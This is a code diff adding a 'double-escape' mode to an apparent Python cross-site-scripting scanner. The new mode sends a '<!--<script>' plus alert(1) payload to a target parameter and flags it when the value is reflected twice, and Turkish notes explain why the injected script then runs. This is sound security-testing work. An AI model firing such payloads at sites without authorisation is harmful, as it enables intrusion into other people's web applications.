@@ -1562,6 +1562,32 @@ def _jsuri_mode(send, mk, pr):
     return None
 
 
+DBLESC = "<!--<script></script></script><script>alert(1)</script>"
+
+
+def _dblesc_mode(send, mk, pr):
+    if pr is None or pr.get("mode") != "normal" or "script" not in (pr.get("contexts") or ()):
+        return None
+    cm = pr.get("char_map") or {}
+    if not (cm.get("<") and cm.get(">")) or (pr.get("body") or "").count(mk) < 2:
+        return None
+    r = send(DBLESC)
+    if r is None or _is_block(r):
+        return None
+    try:
+        txt = r.text or ""
+    except Exception:
+        return None
+    low = txt.lower()
+    a = low.find("<!--<script>")
+    if a < 0 or low.rfind("<script", 0, a) <= low.rfind("</script", 0, a):
+        return None
+    if low.find(DBLESC[12:], a + 12) < 0:
+        return None
+    return {"working": [DBLESC], "status": r.status_code, "body": txt, "ctx": "script",
+            "dblesc": True}
+
+
 def _late_modes(send, mk, pr):
     if pr is None:
         return None
@@ -1569,7 +1595,7 @@ def _late_modes(send, mk, pr):
     if ct and not any(x in ct for x in ("html", "xml", "svg")):
         return None
     return _scheme_mode(send, mk, pr) or _jsuri_mode(send, mk, pr) \
-        or _dropchar_mode(send, mk, pr)
+        or _dblesc_mode(send, mk, pr) or _dropchar_mode(send, mk, pr)
 
 
 SANITIZER_PROBE = '<b>%s</b><a href="/%s">%s</a>'
@@ -1727,6 +1753,13 @@ def _tag_finding(url, param, mk, tm, method="GET"):
         f["note"] = ("suzgec denetimden SONRA %r karakterini siliyor; anahtar sozcuklerin "
                      "icine bu karakter konunca denetim tanimiyor, silinince yuk calisir "
                      "halde kaliyor" % tm["dropchar"])
+    if tm.get("dblesc"):
+        f["probe"] = "dblesc"
+        f["how"] = "script-double-escape"
+        f["note"] = ("deger hem betik blogunun icine hem de sayfanin ilerisine yaziliyor; "
+                     "<!--<script> betik ayristiricisini cift kacis durumuna sokar, blok kendi "
+                     "kapanisinda bitmez ve ikinci yansimadaki </script> ardindan yazilan "
+                     "betik calisir")
     if tm.get("jsuri"):
         f["probe"] = "jsuri"
         f["how"] = "js-uri-decode"
@@ -2029,6 +2062,11 @@ def scan_url(client, url, payloads_list=None, blind=None, evade=False, recall=Fa
                 f = _tag_finding(url, name, mk, tm)
                 _log_param({"mode": "tag", "status": tm["status"]}, "GET", url, name,
                            "bulgu", f, working=tm["working"])
+        if not recall and f is not None and not _weak(f) and not _spent(send):
+            de = _dblesc_mode(send, mk, pr)
+            if de is not None:
+                f["working_payloads"] = de["working"] + [
+                    x for x in f["working_payloads"] if x not in de["working"]]
         if pr is not None and pr.get("mode") == "normal" and "script" in (
                 pr.get("contexts") or ()) and (pr.get("char_map") or {}).get("\\") \
                 and not (f is not None and f.get("working_payloads")):
